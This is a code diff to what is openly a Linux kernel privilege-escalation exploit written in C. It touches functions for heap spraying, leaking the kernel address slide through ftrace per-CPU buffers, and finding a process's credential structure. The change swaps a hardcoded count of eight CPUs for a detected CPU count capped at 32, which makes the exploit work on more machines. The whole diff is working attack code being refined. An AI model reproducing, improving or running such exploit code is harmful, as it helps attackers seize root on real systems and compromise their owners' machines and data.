@@ -67,6 +67,17 @@ static long now_ms(void)
     return ts.tv_sec * 1000LL + ts.tv_nsec / 1000000;
 }
 
+static int ncpu(void)
+{
+    long n = sysconf(_SC_NPROCESSORS_ONLN);
+
+    if (n < 1)
+        n = 1;
+    if (n > 32)
+        n = 32;
+    return (int)n;
+}
+
 static void wr(const char *path, const char *s)
 {
     int fd = open(path, O_WRONLY | O_CLOEXEC);
@@ -257,7 +268,7 @@ static int spray_fire(long n, const unsigned char *buf)
     if (sched_getaffinity(0, sizeof(saved), &saved) < 0)
         return -1;
     per_cpu = n / 8;
-    for (int c = 0; c < 8; c++) {
+    for (int c = 0; c < ncpu(); c++) {
         if (!CPU_ISSET(c, &saved))
             continue;
         CPU_ZERO(&one);
@@ -371,7 +382,7 @@ static void trace_clear(void)
 {
     wr(TR "/tracing_on", "0");
     wr(TR "/trace", "\n");
-    for (int c = 0; c < 8; c++) {
+    for (int c = 0; c < ncpu(); c++) {
         unsigned char tmp[65536];
         while (read_cpu(c, tmp, sizeof(tmp)) > 0)
             ;
@@ -463,7 +474,7 @@ static unsigned long long leak_slide(int *ok)
     pump_until_start(fp, now_ms() + 2000);
     usleep(300000);
     wr(TR "/tracing_on", "0");
-    for (int c2 = 0; c2 < 8; c2++) {
+    for (int c2 = 0; c2 < ncpu(); c2++) {
         long n = read_cpu(c2, raw, BUF_BYTES);
 
         if (n > 0)
@@ -526,7 +537,7 @@ static unsigned long long find_cred(int pid, unsigned long long slide)
         return 0;
     g_dumpcred = getenv("DUMPCRED") != NULL;
     wr(TR "/tracing_on", "0");
-    for (int cpu = 0; cpu < 8; cpu++) {
+    for (int cpu = 0; cpu < ncpu(); cpu++) {
         long n = read_cpu(cpu, raw, BUF_BYTES);
 
         if (n > 0)
@@ -691,7 +702,7 @@ static int spray_verify(unsigned char *buf, unsigned long long target,
         spray_spread(2048, 40, buf);
         wr(TR "/tracing_on", "0");
         if (rawv) {
-            for (int cpu = 0; cpu < 8; cpu++) {
+            for (int cpu = 0; cpu < ncpu(); cpu++) {
                 long n = read_cpu(cpu, rawv, BUF_BYTES);
 
                 if (n <= 0)
@@ -880,7 +891,7 @@ static unsigned long long find_cred_scan(int pid, unsigned long long slide)
 
     if (!raw)
         return 0;
-    for (int cpu = 0; cpu < 8; cpu++) {
+    for (int cpu = 0; cpu < ncpu(); cpu++) {
         long n = read_cpu(cpu, raw, BUF_BYTES);
 
         if (n <= 0)
@@ -962,7 +973,7 @@ static unsigned long long scan_sig(int pid)
         raw = malloc(BUF_BYTES);
     if (!raw)
         return 0;
-    for (int cpu = 0; cpu < 8; cpu++) {
+    for (int cpu = 0; cpu < ncpu(); cpu++) {
         long n = read_cpu(cpu, raw, BUF_BYTES);
 
         if (n > 0)
@@ -1163,7 +1174,7 @@ static int exploit_main(int argc, char **argv)
         usleep(100000);
         raw3 = malloc(BUF_BYTES);
         if (raw3) {
-            for (int cpu3 = 0; cpu3 < 8; cpu3++) {
+            for (int cpu3 = 0; cpu3 < ncpu(); cpu3++) {
                 long n3 = read_cpu(cpu3, raw3, BUF_BYTES);
 
                 if (n3 <= 0)
@@ -1192,7 +1203,7 @@ static int exploit_main(int argc, char **argv)
         unsigned char *rawp = malloc(BUF_BYTES);
 
         if (rawp) {
-            for (int cp = 0; cp < 8; cp++) {
+            for (int cp = 0; cp < ncpu(); cp++) {
                 long np = read_cpu(cp, rawp, BUF_BYTES);
 
                 if (np <= 0)
@@ -1328,7 +1339,7 @@ static int exploit_main(int argc, char **argv)
             memset(&kp, 0, sizeof(kp));
 
             if (rawk) {
-                for (int ck = 0; ck < 8; ck++) {
+                for (int ck = 0; ck < ncpu(); ck++) {
                     long nk = read_cpu(ck, rawk, BUF_BYTES);
 
                     if (nk > 0)
@@ -1388,7 +1399,7 @@ static int exploit_main(int argc, char **argv)
                 wr(TR "/tracing_on", "0");
                 usleep(20000);
                 if (rk2) {
-                    for (int ck = 0; ck < 8; ck++) {
+                    for (int ck = 0; ck < ncpu(); ck++) {
                         long nk = read_cpu(ck, rk2, BUF_BYTES);
 
                         if (nk > 0)
@@ -1716,7 +1727,7 @@ static int exploit_main(int argc, char **argv)
 
             wr(TR "/tracing_on", "0");
             if (dv) {
-                for (int cpu2 = 0; cpu2 < 8; cpu2++) {
+                for (int cpu2 = 0; cpu2 < ncpu(); cpu2++) {
                     long n2 = read_cpu(cpu2, dv, BUF_BYTES);
 
                     if (n2 > 0)
@@ -1758,7 +1769,7 @@ static int exploit_main(int argc, char **argv)
                 unsigned char *raw4 = malloc(BUF_BYTES);
 
                 if (raw4) {
-                    for (int cpu4 = 0; cpu4 < 8; cpu4++) {
+                    for (int cpu4 = 0; cpu4 < ncpu(); cpu4++) {
                         long n4 = read_cpu(cpu4, raw4, BUF_BYTES);
 
                         if (n4 <= 0)
@@ -1821,7 +1832,7 @@ static int exploit_main(int argc, char **argv)
                 unsigned char *raw2 = malloc(BUF_BYTES);
 
                 if (raw2) {
-                    for (int cpu2 = 0; cpu2 < 8; cpu2++) {
+                    for (int cpu2 = 0; cpu2 < ncpu(); cpu2++) {
                         long n2 = read_cpu(cpu2, raw2, BUF_BYTES);
 
                         if (n2 <= 0)
@@ -1862,7 +1873,7 @@ static int exploit_main(int argc, char **argv)
             unsigned char *rd = malloc(BUF_BYTES);
 
             if (rd) {
-                for (int cpu2 = 0; cpu2 < 8; cpu2++) {
+                for (int cpu2 = 0; cpu2 < ncpu(); cpu2++) {
                     long n2 = read_cpu(cpu2, rd, BUF_BYTES);
 
                     if (n2 <= 0)
@@ -1904,7 +1915,7 @@ static int exploit_main(int argc, char **argv)
             if (rp2) {
                 struct pp_ctx pc = { cred, 0 };
 
-                for (int cpu2 = 0; cpu2 < 8; cpu2++) {
+                for (int cpu2 = 0; cpu2 < ncpu(); cpu2++) {
                     long n2 = read_cpu(cpu2, rp2, BUF_BYTES);
 
                     if (n2 > 0)
@@ -1921,7 +1932,7 @@ static int exploit_main(int argc, char **argv)
             if (rp2) {
                 struct pp_ctx pc = { cred, 0 };
 
-                for (int cpu2 = 0; cpu2 < 8; cpu2++) {
+                for (int cpu2 = 0; cpu2 < ncpu(); cpu2++) {
                     long n2 = read_cpu(cpu2, rp2, BUF_BYTES);
 
                     if (n2 > 0)
